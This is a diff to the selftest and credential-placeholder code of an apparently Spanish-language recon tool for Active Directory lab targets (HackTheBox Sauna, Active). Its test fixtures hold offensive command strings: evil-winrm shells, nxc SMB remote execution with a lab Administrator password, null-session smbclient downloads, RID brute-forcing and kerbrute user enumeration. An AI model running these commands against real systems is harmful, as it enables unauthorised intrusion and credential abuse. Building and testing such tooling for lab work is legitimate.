+    assert not _is_ad_dns_artifact("egotistical-bank.local")   # dominio base: no es artefacto
+    _doms_art = ["domaindnszones.egotistical-bank.local", "egotistical-bank.local",
+                 "sauna.egotistical-bank.local"]   # 'domaindnszones' ordena ANTES que 'sauna'
+    _html_art = build_html("10.0.0.1", [], {}, [], [], _doms_art, {}, [], None, "2026-01-01 00:00")
+    assert "recon de <b>10.0.0.1 (sauna.egotistical-bank.local)</b>" in _html_art, \
+        [l for l in _html_art.splitlines() if "recon de" in l]
+    assert _html_art.count("domaindnszones.egotistical-bank.local") == 1   # solo en /etc/hosts, no en el título
+    _md_art = build_markdown("10.0.0.1", [], {}, [], [], _doms_art, {}, [], None, "2026-01-01 00:00")
+    assert _md_art.splitlines()[0] == "# palantir — recon de 10.0.0.1 (sauna.egotistical-bank.local)", \
+        _md_art.splitlines()[0]
     assert "recon en curso" in md_pre_nf and "fuzzing en curso" not in md_pre_nf
 
     # Orden de severidad (crítica primero) y utilidades nuevas, sin tocar la red
@@ -22664,6 +22993,29 @@ def selftest():
                   "next": [], "missing": []}
     _qwx = quick_wins([_qwx_anon, _qwx_reuse])
     assert len(_qwx) == 1 and _qwx[0]["cmds"] == ["evil-winrm -i 10.0.0.1 -u X -p Y   # shell"], _qwx
+
+    # P7-B (operator-asked, HTB Active): una card "ya tienes Administrator (Pwn3d!)" NO debe sugerir
+    # pasos PRE-FOOTHOLD de sesión nula (RID cycling 'queryuser <RID>', descargas 'smbclient -N')
+    # que viven en el footprint SMB anónimo del MISMO protocolo — el quick win debe caer en el paso
+    # credencial. (Antes salían el RID-brute y la descarga -N como 1ºs comandos del admin.)
+    _p7_anon = {"proto": "smb", "title": "SMB / RPC", "ports": [445], "steps": [], "findings": [],
+                "next": ["rpcclient: 'queryuser <RID>' / brute de RIDs con seq+queryuser",
+                         "smbclient //10.129.110.163/Replication -N -c 'get \"x\\GPT.INI\" GPT.INI'   # descargar",
+                         "nxc smb 10.129.110.163 -u Administrator -p Ticketmaster1968 -x whoami   # RCE si admin local"],
+                "missing": []}
+    _p7_reuse = {"proto": "reuse-smb", "title": "Credenciales aportadas — SMB", "ports": [445], "steps": [],
+                 "findings": [("critica", "SMB: credencial aportada «Administrator:Ticketmaster1968» da acceso de ADMINISTRADOR (Pwn3d!)")],
+                 "next": [], "missing": []}
+    _p7_admin = next(w for w in quick_wins([_p7_anon, _p7_reuse]) if "Pwn3d" in w["title"])
+    assert not any("queryuser <RID>" in c for c in _p7_admin["cmds"]), _p7_admin["cmds"]   # no RID-brute anónimo
+    assert not any("smbclient" in c and " -N " in c for c in _p7_admin["cmds"]), _p7_admin["cmds"]   # no descarga -N anónima
+    assert any("-u Administrator -p Ticketmaster1968" in c for c in _p7_admin["cmds"]), _p7_admin["cmds"]   # sí el paso credencial
+    # _cmds_for puro: en un hallazgo POST-foothold filtra los pasos de sesión nula; en uno ANÓNIMO
+    # (sesión nula) los mantiene (ahí el -N SÍ es el paso correcto).
+    assert _cmds_for("SMB: credencial aportada «X» da acceso de ADMINISTRADOR (Pwn3d!)",
+                     ["rpcclient: 'queryuser <RID>' / brute de RIDs", "nxc smb ip -u X -p Y -x whoami"]) == ["nxc smb ip -u X -p Y -x whoami"]
+    assert _cmds_for("SMB: al menos un share legible (READ) vía sesión nula",
+                     ["smbclient //ip/share -N -c ls", "b"]) == ["smbclient //ip/share -N -c ls", "b"]
 
     # El kerbrute inicial (lista PARCIAL, por wordlist, sin credenciales) queda suprimido de
     # Quick Wins cuando YA hay una enumeración de dominio completa (con credenciales) del MISMO
@@ -23751,12 +24103,10 @@ def selftest():
                           [{"port": 88, "name": "kerberos-sec", "scripts": {}}], {}, False)
     assert _kb_cmds == [] and any("DOMINIO" in n for n in _kbres2["next"])
 
-    # Las TRES listas SIEMPRE, incondicionalmente (operator-asked: "haz que palantir ejecute
-    # las 3 wordlists de usernames con kerbrute", tras un caso real en vivo donde jsmith dio 0,
-    # awesome-mix dio 1 ['administrator'] y xato-dup, lanzada A MANO después, encontró ADEMÁS
-    # 'wreed11'/'printserver'/'kleo2' — usuarios que jsmith/awesome-mix NUNCA iban a encontrar,
-    # formato de patrón vs. corpus de nombres reales). Mockea _kerbrute_bin/_userenum_wordlist/
-    # _awesome_mix_wordlist/_xato_dup_wordlist/run_capture — sin red real.
+    # P6 (operator-asked, run real): en automático se corren DOS listas curadas (jsmith +
+    # awesome-mix). xato-net-10-million-usernames-dup.txt YA NO se lanza sola (~624k, 20-30 min,
+    # impracticable y lista equivocada para userenum) — queda como OPT-IN explícito en next[].
+    # Mockea _kerbrute_bin/_userenum_wordlist/_awesome_mix_wordlist/run_capture — sin red real.
     _real_kbbin4 = globals()["_kerbrute_bin"]
     _real_wl4 = globals()["_userenum_wordlist"]
     _real_mix4 = globals()["_awesome_mix_wordlist"]
@@ -23770,14 +24120,14 @@ def selftest():
         if _AWESOME_MIX_USERLISTS[0] in cmd:
             return 0, ("[+] VALID USERNAME:\t svc_sql@corp.local\n"
                        "Done! Tested 25784 usernames (1 valid) in 10 seconds")
-        # xato-dup: encuentra un usuario DISTINTO — el caso real exacto (awesome-mix YA había
-        # encontrado algo, pero xato-dup se ejecuta IGUAL y aporta MÁS, nunca se para en el 1er acierto)
+        # xato-dup NO debe ejecutarse en automático (P6): si el flujo llegara aquí, las
+        # aserciones de abajo (cmd de xato ausente de steps) lo cazarían.
         return 0, ("[+] VALID USERNAME:\t wreed11@corp.local\n"
                    "Done! Tested 624370 usernames (1 valid) in 180 seconds")
     globals()["_kerbrute_bin"] = lambda: "FAKE_KERBRUTE"
     globals()["_userenum_wordlist"] = lambda arg=None: _JSMITH_USERLISTS[0]
     globals()["_awesome_mix_wordlist"] = lambda: _AWESOME_MIX_USERLISTS[0]
-    globals()["_xato_dup_wordlist"] = lambda: _XATO_DUP_USERLISTS[0]
+    globals()["_xato_dup_wordlist"] = lambda: _XATO_DUP_USERLISTS[0]   # instalada, pero ya no se usa en auto
     globals()["run_capture"] = _fake_esc_rc_ok
     globals()["USERENUM_WORDLIST"] = None
     _esc_dir = Path(tempfile.mkdtemp())
@@ -23788,17 +24138,18 @@ def selftest():
         (globals()["_kerbrute_bin"], globals()["_userenum_wordlist"], globals()["_awesome_mix_wordlist"],
          globals()["_xato_dup_wordlist"], globals()["run_capture"], globals()["USERENUM_WORDLIST"]) = (
             _real_kbbin4, _real_wl4, _real_mix4, _real_xato4, _real_rc4b, _real_uw4)
-    assert _esc_found is True, _esc_res
-    # LOS 3 pases corrieron — ni awesome-mix (encontró 1) ni jsmith (encontró 0) frenaron a xato-dup.
+    assert _esc_found is True, _esc_res   # awesome-mix encontró svc_sql
+    # SOLO 2 pases automáticos (jsmith + awesome-mix); xato-dup NO se ejecuta aunque esté instalada.
     assert sum(_JSMITH_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 1
     assert sum(_AWESOME_MIX_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 1
-    assert sum(_XATO_DUP_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 1
+    assert sum(_XATO_DUP_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 0   # P6: no auto-run
     assert any(s == "info" and "48705 nombre(s) de la lista (jsmith.txt), 0 válido(s)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]
     assert any(s == "alta" and "1 usuario(s) AD válidos por kerbrute (awesome-mix-vol1.txt)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]
-    assert any(s == "alta" and "1 usuario(s) AD válidos por kerbrute (xato-net-10-million-usernames-dup.txt)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]
-    # UNIÓN de los dos aciertos (awesome-mix + xato-dup) en ad_users.txt, deduplicada — esto es
-    # justo lo que se perdía antes al parar en el primer escalón con resultado.
-    assert sorted((_esc_dir / "ad_users.txt").read_text().split()) == ["svc_sql", "wreed11"]
+    assert not any("xato-net-10-million" in t for _s, t in _esc_res["findings"]), _esc_res["findings"]   # ningún finding de xato
+    # xato-dup se OFRECE como opt-in en next[] (nunca se corre sola).
+    assert any(_XATO_DUP_USERLISTS[0] in n and "OPT-IN" in n for n in _esc_res["next"]), _esc_res["next"]
+    # ad_users.txt: solo el acierto de awesome-mix (xato no corrió).
+    assert sorted((_esc_dir / "ad_users.txt").read_text().split()) == ["svc_sql"]
 
     # awesome-mix-vol1.txt NI xato-dup instaladas: 1 solo pase (jsmith, 0 usuarios) + sugerencia
     # MANUAL de CADA escalón, SIN segundo/tercer pase de kerbrute — "ningún escalón instalado"
@@ -23827,18 +24178,13 @@ def selftest():
                for n in _esc_res2["next"]), _esc_res2["next"]
     assert any("xato-net-10-million-usernames-dup.txt" in n and "seclists" in n for n in _esc_res2["next"]), _esc_res2["next"]
 
-    # Cadena completa con los 3 instalados y jsmith/awesome-mix sin ningún acierto: los 3 pases
-    # corren igual (ya no depende de si el anterior encontró algo) y xato-dup aporta usuarios que
-    # los otros dos nunca iban a encontrar — el caso real que motivó el 3er escalón.
+    # P6: aunque xato-dup esté instalada, NUNCA corre en automático — ni siquiera cuando jsmith y
+    # awesome-mix no encuentran a nadie. Solo 2 pases + el opt-in; xato no "rescata" el run.
     _esc_cmds4 = []
 
     def _fake_esc_rc_chain(cmd, timeout=None, quiet=False, **kw):
         _esc_cmds4.append(cmd)
-        if _JSMITH_USERLISTS[0] in cmd or _AWESOME_MIX_USERLISTS[0] in cmd:
-            return 0, "Done! Tested 10000 usernames (0 valid) in 5 seconds"
-        return 0, ("[+] VALID USERNAME:\t charlie@soupedecode.local\n"
-                   "[+] VALID USERNAME:\t admin@soupedecode.local\n"
-                   "Done! Tested 624370 usernames (2 valid) in 230 seconds")
+        return 0, "Done! Tested 10000 usernames (0 valid) in 5 seconds"
     globals()["_kerbrute_bin"] = lambda: "FAKE_KERBRUTE"
     globals()["_userenum_wordlist"] = lambda arg=None: _JSMITH_USERLISTS[0]
     globals()["_awesome_mix_wordlist"] = lambda: _AWESOME_MIX_USERLISTS[0]
@@ -23853,26 +24199,24 @@ def selftest():
         (globals()["_kerbrute_bin"], globals()["_userenum_wordlist"], globals()["_awesome_mix_wordlist"],
          globals()["_xato_dup_wordlist"], globals()["run_capture"], globals()["USERENUM_WORDLIST"]) = (
             _real_kbbin4, _real_wl4, _real_mix4, _real_xato4, _real_rc4b, _real_uw4)
-    assert _esc_found4 is True, _esc_res4
-    assert len(_esc_cmds4) == 3, _esc_cmds4   # los 3 escalones: jsmith, awesome-mix, xato-dup
-    assert sum(_XATO_DUP_USERLISTS[0] in c for s in _esc_res4["steps"] for c in [s["cmd"]]) == 1
-    assert any(s == "alta" and "2 usuario(s) AD válidos por kerbrute (xato-net-10-million-usernames-dup.txt)" in t
-               for s, t in _esc_res4["findings"]), _esc_res4["findings"]
-    assert sorted((_esc_dir4 / "ad_users.txt").read_text().split()) == ["admin", "charlie"]
+    assert _esc_found4 is False, _esc_res4   # nadie encontrado: xato NO corre para "rescatar"
+    assert len(_esc_cmds4) == 2, _esc_cmds4   # solo jsmith + awesome-mix
+    assert not any(_XATO_DUP_USERLISTS[0] in c for c in _esc_cmds4), _esc_cmds4   # xato nunca se ejecutó
+    assert any(_XATO_DUP_USERLISTS[0] in n and "OPT-IN" in n for n in _esc_res4["next"]), _esc_res4["next"]
+    assert not (_esc_dir4 / "ad_users.txt").exists() or not (_esc_dir4 / "ad_users.txt").read_text().strip()
 
-    # Si el 2º escalón (awesome-mix) se corta por TIMEOUT (parcial), la cadena SIGUE igual al 3º
-    # — ya NO se para por nada (ni 0 usuarios, ni parcial): el objetivo es cobertura máxima, no
-    # ahorrar tiempo parando pronto. xato-dup corre igual y lo que encuentre se suma.
+    # Un pase PARCIAL (cortado por timeout) NO frena el escalón siguiente: si jsmith se corta,
+    # awesome-mix se ejecuta igual (cobertura, no "parar pronto"). xato-dup sigue sin correr (P6).
     _esc_cmds5 = []
 
     def _fake_esc_rc_partial(cmd, timeout=None, quiet=False, **kw):
         _esc_cmds5.append(cmd)
         if _JSMITH_USERLISTS[0] in cmd:
-            return 0, "Done! Tested 48705 usernames (0 valid) in 20 seconds"
-        if _AWESOME_MIX_USERLISTS[0] in cmd:
             return None, "Tested 9000 usernames so far"   # rc=None: run_capture cortó por timeout
-        return 0, ("[+] VALID USERNAME:\t kleo2@corp.local\n"
-                   "Done! Tested 624370 usernames (1 valid) in 180 seconds")
+        if _AWESOME_MIX_USERLISTS[0] in cmd:
+            return 0, ("[+] VALID USERNAME:\t kleo2@corp.local\n"
+                       "Done! Tested 25784 usernames (1 valid) in 60 seconds")
+        return 0, "Done! Tested 10 usernames (0 valid) in 1 seconds"
     globals()["_kerbrute_bin"] = lambda: "FAKE_KERBRUTE"
     globals()["_userenum_wordlist"] = lambda arg=None: _JSMITH_USERLISTS[0]
     globals()["_awesome_mix_wordlist"] = lambda: _AWESOME_MIX_USERLISTS[0]
@@ -23887,9 +24231,9 @@ def selftest():
         (globals()["_kerbrute_bin"], globals()["_userenum_wordlist"], globals()["_awesome_mix_wordlist"],
          globals()["_xato_dup_wordlist"], globals()["run_capture"], globals()["USERENUM_WORDLIST"]) = (
             _real_kbbin4, _real_wl4, _real_mix4, _real_xato4, _real_rc4b, _real_uw4)
-    assert len(_esc_cmds5) == 3, _esc_cmds5   # jsmith + awesome-mix (parcial) + xato-dup — LOS 3, nada frena la cadena
-    assert any(_XATO_DUP_USERLISTS[0] in c for c in _esc_cmds5), _esc_cmds5
-    assert _esc_found5 is True, _esc_res5   # xato-dup SÍ encontró, aunque el escalón anterior quedase parcial
+    assert len(_esc_cmds5) == 2, _esc_cmds5   # jsmith (parcial) + awesome-mix — el parcial no frenó la cadena
+    assert not any(_XATO_DUP_USERLISTS[0] in c for c in _esc_cmds5), _esc_cmds5   # xato no se ejecuta (P6)
+    assert _esc_found5 is True, _esc_res5   # awesome-mix encontró kleo2 pese al jsmith parcial
     assert (_esc_dir5 / "ad_users.txt").read_text().strip() == "kleo2"
 
     # --userenum-wordlist (el operador trajo la suya): NUNCA escala, aunque dé 0 usuarios — ya
@@ -25558,8 +25902,6 @@ def _fill_cred_placeholder(footprints):
         admin_h = fpr.pop("_valid_cred_hash_admin", False)
         if cred_h and (best_hash is None or (admin_h and not best_hash_admin)):
             best_hash, best_hash_admin = cred_h, admin_h
-    if not best and not best_hash:
-        return
     # shlex.quote en TODAS las formas (no solo '-u/-p'): una contraseña con espacio/comilla/$ dejaba
     # el comando roto en las formas '/u:.. /p:..' (xfreerdp), "USER:'PASS'" (SOAPy) y 'USER:PASS'
     # (URL impacket), que insertaban user/secret CRUDOS. Con quoting, el shell entrega el argumento
@@ -25587,6 +25929,25 @@ def _fill_cred_placeholder(footprints):
                              .replace("-hashes :HASH", f"-hashes :{hhq}")
                              .replace("USER@", f"{huq}@")
                             for n in fpr["next"]]
+    # P3 (operator-asked, bug real Sauna): una línea de pass-the-hash (-H HASH / /pth:HASH /
+    # -hashes :HASH) solo debe aparecer si palantir tiene un hash NTLM REAL — aportado (-H) o
+    # recuperado de un dump. Si NO lo hay (ni anónimo ni con solo plaintext), se ELIMINA: con la
+    # contraseña ya rellenada al lado, la línea '-u USER -H HASH' era ruido impracticable camuflado
+    # entre comandos reales. Simétrico: si hay hash pero NINGÚN plaintext, se quitan las líneas de
+    # contraseña con placeholder (el operador no tiene contraseña que poner). Si no hay NINGUNA
+    # credencial, el 'menú' de contraseña se mantiene como guía de 'cuando consigas una' (no se
+    # camufla con nada real), pero las variantes PtH sí se van: tampoco se pueden ejecutar.
+    _pth_ph = ("-H HASH", "/pth:HASH", "-hashes :HASH")
+    _pw_ph = ("-u USER -p PASS", "/u:USER /p:PASS", "USER:'PASS'", "USER:PASS")
+    for fpr in footprints:
+        pruned = []
+        for n in fpr["next"]:
+            if not best_hash and any(tok in n for tok in _pth_ph):
+                continue   # PtH sin hash real → fuera
+            if best_hash and not best and any(tok in n for tok in _pw_ph):
+                continue   # solo hash, sin plaintext → fuera las de contraseña con placeholder
+            pruned.append(n)
+        fpr["next"] = pruned
 
 
 def _combine_relay_opportunity(footprints, ip):
